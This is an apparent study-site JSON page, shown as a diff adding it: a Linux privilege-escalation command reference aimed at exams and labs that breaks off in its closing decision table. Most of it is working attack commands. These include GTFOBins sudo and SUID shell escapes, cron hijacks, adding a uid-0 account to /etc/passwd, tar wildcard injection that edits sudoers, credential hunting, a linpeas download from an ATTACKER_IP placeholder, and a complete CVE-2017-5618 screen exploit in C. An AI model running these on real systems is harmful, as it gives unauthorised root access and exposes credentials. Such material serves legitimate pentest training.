@@ -1,0 +1,1142 @@
+{
+ "id": "4011e51238b58177854fcfe83c31ef5d",
+ "slug": "linux-privesc",
+ "title": "Linux Privilege Escalation — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🐧",
+ "sector": "privesc",
+ "group": "privesc",
+ "groupLabel": "Privilege Escalation",
+ "kind": "privesc",
+ "order": 10,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "linux",
+  "privesc"
+ ],
+ "description": "go from a low-privilege shell to root by checking the five things that actually pay — sudo rights, SUID/SGID, capabilities, cron, and writable system files — before running any automated scanner.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "linux-privesc-why-manual-first",
+   "title": "Why manual first",
+   "rawTitle": "Why manual first",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Automated tools (LinPEAS, pspy) are excellent at **coverage** and terrible at **judgement**. They print 400 lines; the exam gives you 24 points for acting on the right one. Manual checks cost 15-20 minutes and usually find the intended path; the scanner is for when they don't."
+    },
+    {
+     "type": "p",
+     "text": "**Order:** manual (Section A-F) → decision point (Section J) → automated (Section H-I) → kernel exploits last."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-triage-in-60-seconds",
+   "title": "Triage in 60 seconds",
+   "rawTitle": "A. Triage in 60 seconds",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-01",
+     "n": "01",
+     "title": "Who am I and what can I run?",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "id; whoami; sudo -l; sudo -V"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "group membership (sudo, adm, docker, lxd), `NOPASSWD` entries, `(ALL: ALL) ALL`, and the sudo version.",
+      "decision": "any `NOPASSWD` binary → Step 02. `(ALL: ALL) ALL` with a known password → `sudo su -`. Nothing → Step 03.",
+      "next": "Step 02.",
+      "mistake": "running `sudo -l` and stopping at the password prompt. If sudo wants a password, you do not have passwordless rights — read the rest of the output anyway.",
+      "evidence": "the exact `sudo -l` output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-02",
+     "n": "02",
+     "title": "Turn a sudo right into a shell",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo -l\n# then match the binary against GTFOBins, e.g.\nsudo vim -c ':!/bin/sh'\nsudo find . -exec /bin/sh \\; -quit\nsudo awk 'BEGIN {system(\"/bin/sh\")}'\nsudo env /bin/sh\nsudo python3 -c 'import os; os.system(\"/bin/sh\")'\nsudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `#` prompt.",
+      "decision": "the listed binary is not in GTFOBins → Step 03 (version bugs) or Step 12 (PATH hijack, if the sudo command calls another binary).",
+      "next": "capture proof.",
+      "mistake": "assuming a sudo rule ending in a specific argument can't be escaped. Payloads usually go **after** the binary, and `;`/`-c` often allow a command.",
+      "evidence": "`id` as root in the same session where `sudo -l` was shown."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-03",
+     "n": "03",
+     "title": "Is sudo itself vulnerable?",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "sudo --version"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "versions affected by known sudo bugs (e.g. CVE-2021-3156 \"Baron Samedit\", CVE-2019-14287 `-u#-1`).",
+      "decision": "version matches a public advisory → read the exploit's requirements before running it. Many need specific sudoers entries.",
+      "next": "exploit, or move to Section B.",
+      "mistake": "firing a sudo CVE because the version \"looks old\" without checking the distribution's backported patches.",
+      "evidence": "the version string plus the advisory."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-suid-and-sgid",
+   "title": "SUID and SGID",
+   "rawTitle": "B. SUID and SGID",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-04",
+     "n": "04",
+     "title": "Find SUID binaries",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "find / -perm -4000 -type f 2>/dev/null\nfind / -perm -2000 -type f 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "anything outside the standard set (su, passwd, mount, ping, sudo). Unusual names are the lead.",
+      "decision": "a non-standard binary → Step 05. Only standard binaries → check versions and move to Section C.",
+      "next": "Step 05.",
+      "mistake": "ignoring the **owner**. A SUID binary owned by root is interesting; one owned by a normal user is usually a leftover.",
+      "evidence": "the file list with `ls -l` for the interesting entries."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-05",
+     "n": "05",
+     "title": "Exploit a SUID binary",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls -l /usr/local/bin/<BINARY>\n/usr/local/bin/<BINARY> --help\n# GTFOBins SUID patterns\nfind . -exec /bin/sh -p \\; -quit\n./<BINARY>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `#` prompt, or a file-read primitive.",
+      "decision": "not in GTFOBins → `strings` it for embedded paths, check its version, or look for a shared-library hijack.",
+      "next": "proof, then stop.",
+      "mistake": "running a SUID binary in a directory you control and losing the privilege because the binary drops it. Check `ls -l` for the `s` bit before and after.",
+      "evidence": "`id` showing `euid=0`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-06",
+     "n": "06",
+     "title": "SGID and writable binaries",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "find / -perm -2000 -type f 2>/dev/null\nfind / -type f -writable -not -path '/proc/*' 2>/dev/null | head -50"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "SGID binaries in unusual groups (adm, disk), and root-owned scripts you can edit.",
+      "decision": "a root-owned script or binary you can write → replace its contents with a shell (keep a backup first).",
+      "next": "run it and check `id`.",
+      "mistake": "overwriting a file you need later. Copy it to `/tmp` first.",
+      "evidence": "the writable file and its new behaviour."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-capabilities",
+   "title": "Capabilities",
+   "rawTitle": "C. Capabilities",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-07",
+     "n": "07",
+     "title": "Find file capabilities",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "getcap -r / 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`cap_setuid+ep`, `cap_setgid+ep`, `cap_dac_read_search+ep`, `cap_sys_admin+ep`.",
+      "decision": "`cap_setuid` on an interpreter → Step 08. `cap_dac_read_search` → read `/etc/shadow` directly.",
+      "next": "Step 08.",
+      "mistake": "looking only for SUID and forgetting capabilities, which are the modern equivalent and far less noisy.",
+      "evidence": "the `getcap` line."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-08",
+     "n": "08",
+     "title": "Abuse the capability",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# cap_setuid on python\npython3 -c 'import os; os.setuid(0); os.system(\"/bin/sh\")'\n# cap_dac_read_search\n<python3> -c 'print(open(\"/etc/shadow\").read())'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a root shell or the shadow file.",
+      "decision": "root shell → proof. Shadow readable → crack hashes, then `su`.",
+      "next": "proof or cracking.",
+      "mistake": "using the wrong interpreter path — `getcap` names the exact binary; use that one.",
+      "evidence": "`id` after the escape."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-cron-and-timers",
+   "title": "Cron and timers",
+   "rawTitle": "D. Cron and timers",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-09",
+     "n": "09",
+     "title": "Enumerate scheduled work",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cat /etc/crontab\nls -la /etc/cron.d /etc/cron.daily /etc/cron.hourly 2>/dev/null\ncrontab -l 2>/dev/null\nsystemctl list-timers --all 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a job running as root that executes a script in a writable location, or a wildcard (`*`) in a directory you control.",
+      "decision": "writable script → Step 10. Wildcard in a writable dir → tar/rsync wildcard injection.",
+      "next": "Step 10.",
+      "mistake": "only running `crontab -l` — that shows **your** jobs, not root's. `/etc/crontab` and `/etc/cron.d` matter more.",
+      "evidence": "the crontab line with its user field."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-10",
+     "n": "10",
+     "title": "Hijack the job",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls -la /path/to/script.sh\ncp /path/to/script.sh /tmp/script.sh.bak\nprintf '#!/bin/sh\ncp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash\n' > /path/to/script.sh\n# wait for the next run\n/tmp/rootbash -p"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`/tmp/rootbash` appearing with the SUID bit.",
+      "decision": "the job is not writable → check whether its **directory** is (you can replace the script), or whether it calls a binary via a relative path.",
+      "next": "proof.",
+      "mistake": "making the payload noisy or deleting the original script. Back it up; the box must stay usable.",
+      "evidence": "the modified script, the resulting SUID binary, `id` as root."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-writable-system-files",
+   "title": "Writable system files",
+   "rawTitle": "E. Writable system files",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-11",
+     "n": "11",
+     "title": "Check the files that define identity",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ls -la /etc/passwd /etc/shadow /etc/sudoers /etc/sudoers.d/ 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`-rw-rw-rw-` on `/etc/passwd`, or any write bit for your user on shadow/sudoers.",
+      "decision": "passwd writable → Step 12. shadow readable → Step 13.",
+      "next": "Step 12.",
+      "mistake": "assuming `/etc/passwd` is never writable. Misconfigured containers and lab builds do it often.",
+      "evidence": "the `ls -l` line."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-12",
+     "n": "12",
+     "title": "Add a root account (passwd writable)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "openssl passwd -1 -salt x pwned\n# append:  pwned:<HASH>:0:0:root:/root:/bin/bash\necho 'pwned:<HASH>:0:0:root:/root:/bin/bash' >> /etc/passwd\nsu pwned"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a root shell from `su pwned`.",
+      "decision": "`su` asks for a password → the hash format is wrong; regenerate it.",
+      "next": "proof.",
+      "mistake": "using a modern `$6$` hash in the passwd field — `su` expects the format the system's PAM is configured for; MD5 (`$1$`) is the safe default in labs.",
+      "evidence": "the new line and `id` after `su`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-13",
+     "n": "13",
+     "title": "Read or write shadow",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cat /etc/shadow 2>/dev/null | head\n# if writable, replace root's hash with a known one\nopenssl passwd -1 -salt x pwned"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "readable hashes → crack offline; writable → replace root's hash.",
+      "decision": "crack succeeds → `su root`.",
+      "next": "proof.",
+      "mistake": "cracking with the wrong mode. Confirm the hash prefix (`$1$` MD5, `$6$` SHA-512) before choosing a hashcat mode.",
+      "evidence": "the hash line and the recovered password."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-14",
+     "n": "14",
+     "title": "PATH hijacking",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "echo $PATH\n# if a root cron/SUID program calls a binary without a full path:\nmkdir -p /tmp/evil && printf '#!/bin/sh\n/bin/sh\n' > /tmp/evil/<BINARY>\nchmod +x /tmp/evil/<BINARY>\nexport PATH=/tmp/evil:$PATH"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a root-run program that calls `service`, `ps`, `ifconfig` etc. without `/usr/bin/`.",
+      "decision": "the program runs with a clean PATH → this fails; check for relative-path execution instead.",
+      "next": "trigger the program.",
+      "mistake": "assuming every cron job inherits your PATH. Most define their own; verify before spending time.",
+      "evidence": "the hijacked binary and the root shell it produced."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-nfs-credentials-and-services",
+   "title": "NFS, credentials, and services",
+   "rawTitle": "F. NFS, credentials, and services",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-15",
+     "n": "15",
+     "title": "NFS with no_root_squash",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "either",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "showmount -e <TARGET_IP>\nmkdir -p /tmp/nfs && sudo mount -t nfs <TARGET_IP>:/<SHARE> /tmp/nfs -o nolock\nsudo cp /bin/bash /tmp/nfs/rootbash && sudo chmod +s /tmp/nfs/rootbash\n# on the target:\n/tmp/nfs/rootbash -p"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`no_root_squash` in `/etc/exports`, and a SUID bash you created from Kali.",
+      "decision": "the mount is read-only or squashes root → dead end; try writing a cron entry instead.",
+      "next": "run the binary on the target.",
+      "mistake": "creating the SUID file as your normal user — it must be created by **root** (hence `sudo` on Kali) for the bit to survive.",
+      "evidence": "the `showmount` output and `id` on the target."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-16",
+     "n": "16",
+     "title": "Hunt for credentials on disk",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "cat ~/.bash_history 2>/dev/null\nfind / -name '*.kdbx' -o -name 'id_rsa' -o -name '*.ovpn' 2>/dev/null\ngrep -RIn -E 'password|passwd|pwd=' /var/www /opt /home 2>/dev/null | head -30\nls -la /var/backups /tmp 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "database passwords in web configs, SSH keys, backup archives, a `.bash_history` containing `mysql -u root -p...`.",
+      "decision": "a password works for `su`/`sudo` → done. A key is found → try it against local users.",
+      "next": "use the credential.",
+      "mistake": "only grepping for the word \"password\". Also search `pass`, `pwd`, `secret`, `token`, and connection strings.",
+      "evidence": "the file path and the exact line."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-17",
+     "n": "17",
+     "title": "Processes, ports and groups",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ps aux --sort=-%cpu | head -20\nss -tlnp\nid\ndocker ps 2>/dev/null"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a root process running from a writable directory, an internal service bound to [localhost](http://localhost), and membership of `docker` or `lxd`.",
+      "decision": "`docker` group → Step 18. Root process in a writable path → Step 10 logic.",
+      "next": "Step 18, or pivot to the internal service.",
+      "mistake": "ignoring [localhost](http://localhost)-only ports — they are usually the unreachable-from-outside admin service that grants root.",
+      "evidence": "the process/port list."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-18",
+     "n": "18",
+     "title": "Docker group to root",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a shell with the host filesystem mounted at `/mnt`.",
+      "decision": "image not present and no internet → use an existing image (`docker images`).",
+      "next": "read `/mnt/root/proof.txt`.",
+      "mistake": "treating docker group membership as a minor finding. It is root, every time.",
+      "evidence": "`id` inside the chroot."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-kernel-exploits",
+   "title": "Kernel exploits",
+   "rawTitle": "G. Kernel exploits",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-19",
+     "n": "19",
+     "title": "Version and matching exploits",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "uname -a; cat /etc/os-release\nsearchsploit linux kernel $(uname -r | cut -d- -f1)"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a kernel version matching a local privilege-escalation CVE (DirtyPipe, PwnKit via pkexec, OverlayFS).",
+      "decision": "a match → read the exploit fully; confirm the distro's patch level before running. **Prefer a configuration flaw over a kernel exploit** on the exam — a kernel panic costs the machine.",
+      "next": "run only after a snapshot/revert is acceptable.",
+      "mistake": "running DirtyPipe/PwnKit blind because the kernel \"looks old\". Check `pkexec --version` and the patch date.",
+      "evidence": "the version, the exploit name, and why you believed it applied."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-automated-enumeration-after-manual",
+   "title": "Automated enumeration (after manual)",
+   "rawTitle": "H. Automated enumeration (after manual)",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-20",
+     "n": "20",
+     "title": "LinPEAS",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# serve from Kali\npython3 -m http.server 8000\n# on target\nwget http://<ATTACKER_IP>:8000/linpeas.sh -O /tmp/linpeas.sh\nchmod +x /tmp/linpeas.sh\n/tmp/linpeas.sh -a 2>&1 | tee <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the red/yellow 99% findings — SUID, capabilities, cron, <code>.ssh, credentials, kernel.",
+      "decision": "every red finding still needs manual confirmation. LinPEAS reports possibilities, not vulnerabilities.",
+      "next": "verify the top finding by hand, then exploit it.",
+      "mistake": "pasting LinPEAS output into a report as if it were a finding. The report needs the command you ran **after** it.",
+      "evidence": "the scan output (as an appendix) plus your manual confirmation."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-21",
+     "n": "21",
+     "title": "pspy (watch what root runs)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "./pspy64 -pf -i 1000"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "recurring root commands with relative paths, writable scripts, or credentials in arguments.",
+      "decision": "a repeating job appears → Step 10.",
+      "next": "modify the target of the job.",
+      "mistake": "running pspy for 30 seconds. Cron fires on the minute — watch for at least 2-3 minutes.",
+      "evidence": "the command line of the job you hijacked."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-wildcards-restricted-shells-and-vulnerable-services",
+   "title": "Wildcards, restricted shells and vulnerable services",
+   "rawTitle": "Wildcards, restricted shells and vulnerable services",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "linux-privesc-22",
+     "n": "22",
+     "title": "Exploit a wildcard in a privileged command",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "grep -rnw \"\\*\" /etc/cron* /etc/crontab /var/spool/cron/crontabs/ 2>/dev/null\ngrep -rnE \"\\b(tar|rsync|chown|chmod|zip)\\b.*(\\*|\\?)\" /etc /var/spool/cron /opt /usr/local 2>/dev/null"
+      },
+      {
+       "lang": "bash",
+       "code": "cd <PATH>\necho 'echo \"$(whoami) ALL=(root) NOPASSWD: ALL\" >> /etc/sudoers' > root.sh\nchmod +x root.sh\ntouch -- \"--checkpoint=1\"\ntouch -- \"--checkpoint-action=exec=sh root.sh\"\nls -la -- --*\nsudo -l"
+      },
+      {
+       "lang": "bash",
+       "code": "# alternative: stage a SUID bash instead of editing sudoers\necho -e '#!/bin/sh\\ncp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' > shell.sh\nchmod +x shell.sh\ntouch -- \"--checkpoint-action=exec=sh shell.sh\"\n/tmp/rootbash -p"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a root cron or timer that runs `tar`, `rsync`, `chown` or `zip` with `*` in a directory you can write to. The filename becomes an option because the shell expands the glob before the program parses its arguments.",
+      "decision": "injection files appear in the directory → wait for the next schedule and check `sudo -l`. The command names every file explicitly, or runs in a directory you cannot write → wildcard abuse does not apply; go back to Step 10.",
+      "next": "Step 02 to use the new sudo right, or the SUID commands in Step 05.",
+      "mistake": "creating the file without `--`. `touch \"--checkpoint=1\"` creates a file called `--checkpoint=1` only because of the `--`; without it, `touch` treats it as an option and errors.",
+      "evidence": "the cron line, the injected filenames, and the `sudo -l` output."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-23",
+     "n": "23",
+     "title": "Escape a restricted shell",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "echo \"$SHELL\"; echo \"$PATH\"\ncompgen -c | sort -u | head -50\necho \"$(<flag.txt)\"\nwhile IFS= read -r line; do echo \"$line\"; done < flag.txt"
+      },
+      {
+       "lang": "bash",
+       "code": "awk 'BEGIN {system(\"/bin/bash\")}'\nvim -c ':!/bin/bash'\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`rbash`, a narrow `PATH`, no `cd`, and no redirection. `compgen -c` lists what the shell still allows.",
+      "decision": "an allowed interpreter can spawn a process → escape with it. Only file-reading builtins work → read the target file directly (key, flag, config) without leaving the shell. Nothing useful → try the pager escape in an allowed tool (`less` then `!sh`, `man`, `find -exec`).",
+      "next": "Step 02 once you have a normal shell.",
+      "mistake": "trying `cd /` or `>` redirection inside `rbash`. They are blocked; use a program the shell still allows.",
+      "evidence": "the shell and `PATH` output, the allowed command list, and the escape that worked."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "linux-privesc-24",
+     "n": "24",
+     "title": "Check local services and installed versions",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "target",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ss -tulpn\ndpkg -l 2>/dev/null | grep -E \"screen|sudo|polkit|pkexec|exim|cups\"\nscreen -v 2>/dev/null; ls -la \"$(command -v screen)\" 2>/dev/null\nuname -a; cat /etc/os-release"
+      },
+      {
+       "lang": "bash",
+       "code": "# worked example only: SUID screen 4.5.0, CVE-2017-5618\ncat > /tmp/libhax.c <<'EOF'\n#include <stdio.h>\n#include <unistd.h>\n#include <sys/stat.h>\n__attribute__ ((__constructor__))\nvoid dropshell(void){\n    chown(\"/tmp/rootshell\", 0, 0);\n    chmod(\"/tmp/rootshell\", 04755);\n    unlink(\"/etc/ld.so.preload\");\n}\nEOF\ngcc -fPIC -shared -ldl -o /tmp/libhax.so /tmp/libhax.c\ncat > /tmp/rootshell.c <<'EOF'\n#include <stdio.h>\n#include <unistd.h>\nint main(void){\n    char *args[] = {\"/bin/sh\", NULL};\n    setuid(0); setgid(0); seteuid(0); setegid(0);\n    execvp(args[0], args);\n}\nEOF\ngcc -o /tmp/rootshell /tmp/rootshell.c\ncd /etc && umask 000 && screen -D -m -L ld.so.preload echo -ne \"\\x0a/tmp/libhax.so\"\nscreen -ls\n/tmp/rootshell"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a localhost-only service running as root, an old `screen` (4.5.0), `sudo` before 1.9.5p2, `pkexec` before 0.120, or an outdated `exim`/`cups`. Version plus a public exploit is the only reason to go down this path.",
+      "decision": "the exact version is vulnerable and the service runs as root → test it deliberately, with a snapshot where possible. No matching exploit → stay with configuration abuse (Steps 02-18); a service PoC is the last resort.",
+      "next": "run the specific exploit, then Step 02 to consolidate.",
+      "mistake": "firing a kernel or service PoC at an exam host without checking the version. A bad exploit panics the box and the points are gone.",
+      "evidence": "the version output, the listening service, and the exploit's source and result."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "linux",
+     "tags": [
+      "linux",
+      "privesc"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-decision-tree-manual-to-automated",
+   "title": "Decision tree: manual to automated",
+   "rawTitle": "I. Decision tree: manual to automated",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "What you found",
+      "Do this",
+      "Do **not**"
+     ],
+     "rows": [
+      [
